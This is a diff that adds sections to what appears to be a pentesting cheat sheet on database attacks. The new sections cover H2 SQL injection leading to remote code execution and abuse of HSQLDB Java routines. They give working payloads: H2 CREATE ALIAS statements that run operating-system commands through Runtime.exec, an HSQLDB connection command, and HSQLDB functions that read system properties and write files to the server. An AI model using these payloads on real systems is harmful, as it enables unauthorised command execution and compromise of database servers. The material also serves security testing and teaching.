@@ -151,3 +151,77 @@ SELECT lo_unlink(<loid>)
 -- or
 \lo_unlink <loid>
 ```
+
+## H2 SQLi to RCE
+
+Define a user-defined function (alias) running Java code.
+
+Alias returning command output as string; useful when performing UNION based SQLi:
+
+```sql
+CREATE ALIAS EXEC AS 'String e(String cmd) throws java.io.IOException {java.lang.Runtime rt= java.lang.Runtime.getRuntime();java.lang.Process process = rt.exec(cmd);java.io.BufferedReader reader = new java.io.BufferedReader(new java.io.InputStreamReader(process.getInputStream()));java.lang.StringBuilder builder = new java.lang.StringBuilder();String line = null;while ( (line = reader.readLine()) != null) {builder.append(line);}; return builder.toString();}'
+```
+
+Alias running a command without returning any input:
+
+```sql
+CREATE ALIAS EXEC AS 'void e(String cmd) throws java.io.IOException {java.lang.Runtime rt= java.lang.Runtime.getRuntime();rt.exec(cmd);}'
+```
+
+**Note**: it's possible to use `$$` as string delimiter instead of `'`.
+
+## HSQLDB
+
+SQLDB (HyperSQL DataBase) is a relational database management system written in Java. It supports a wide range of SQL standards and can run in-memory or in server mode. It is often used in Java applications for lightweight database needs.
+
+- HSQLDB ommonly port is `9001`.
+- It's possible to connect to an HSQLDB instance using the HSQLDB client tool, which is included in the `hsqldb.jar` file downloadable from the official [HSQLDB website](https://sourceforge.net/projects/hsqldb/files/hsqldb/).
+
+
+```bash
+java -cp hsqldb.jar org.hsqldb.util.DatabaseManagerSwing --url jdbc:hsqldb:hsql://<target host>:9001/CRX --user <user> --password <password>
+```
+
+HSQLDB servers rely on **Access Control Lists (ACLs)** or network layer protections to restrict access beyond usernames and passwords:
+
+- ACLs may be defined in `.properties`  files.
+
+HSQLDB supports custom Java routines, which means you can execute Java code from within the database. This feature can be leveraged for advanced actions like limited remote code execution.
+
+- Beside Standard Java Libraries, Java routines can use all static methods in libraries that are currently loaded in the classpath. 
+
+Create a custom function that return currently system properties:
+
+```sql
+/* Create the function*/
+ CREATE FUNCTION systemprop(IN key VARCHAR) RETURNS VARCHAR 
+  LANGUAGE JAVA 
+  DETERMINISTIC NO SQL
+  EXTERNAL NAME 'CLASSPATH:java.lang.System.getProperty'
+
+/* Retrieve classpath*/
+VALUES(systemprop('java.class.path'))
+
+/* Retrieve classpath*/
+VALUES(systemprop('user.dir'))
+```
+
+Invoked methods must follow these requirements:
+
+- The method must be static.
+- The method parameters must be primitives or types that map to SQL types.
+- The method must return a primitive, an object that maps to a SQL type, or _void_.
+- The method must run code directly or write files to the system.
+
+File write custom procedure using `com.sun.org.apache.xml.internal.security.utils.JavaUtils.writeBytesToFilename`:
+
+```sql
+/* Define file write procedure*/
+CREATE PROCEDURE writeBytesToFilename(IN paramString VARCHAR, IN paramArrayOfByte VARBINARY(1024)) 
+  LANGUAGE JAVA 
+  DETERMINISTIC NO SQL
+  EXTERNAL NAME 'CLASSPATH:com.sun.org.apache.xml.internal.security.utils.JavaUtils.writeBytesToFilename'
+  
+/* Invoke the procedure - data is ASCII HEX encoded*/
+call writeBytesToFilename('test.txt', cast ('497420776f726b656421' AS VARBINARY(1024)))
+```
